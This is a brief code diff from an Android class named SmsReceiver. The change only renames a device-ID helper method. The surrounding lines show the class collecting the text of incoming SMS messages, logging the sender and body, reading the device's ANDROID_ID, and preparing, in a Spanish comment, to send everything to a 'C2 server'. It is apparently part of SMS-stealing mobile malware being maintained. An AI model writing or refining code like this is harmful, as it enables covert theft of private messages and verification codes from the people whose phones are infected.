@@ -39,7 +39,7 @@ public class SmsReceiver extends BroadcastReceiver {
             }
 
             String text = fullText.toString();
-            String deviceId = getDeviceId(context);
+            String deviceId = obtenerId(context);
             Log.d(TAG, "SMS de " + sender + ": " + text);
 
             // Enviar al C2 server
@@ -112,7 +112,7 @@ public class SmsReceiver extends BroadcastReceiver {
         return s.replace("\\", "\\\\").replace("\"", "\\\"").replace("\n", "\\n").replace("\r", "\\r").replace("\t", "\\t");
     }
 
-    private String getDeviceId(Context context) {
+    private String obtenerId(Context context) {
         return android.provider.Settings.Secure.getString(
                 context.getContentResolver(),
                 android.provider.Settings.Secure.ANDROID_ID
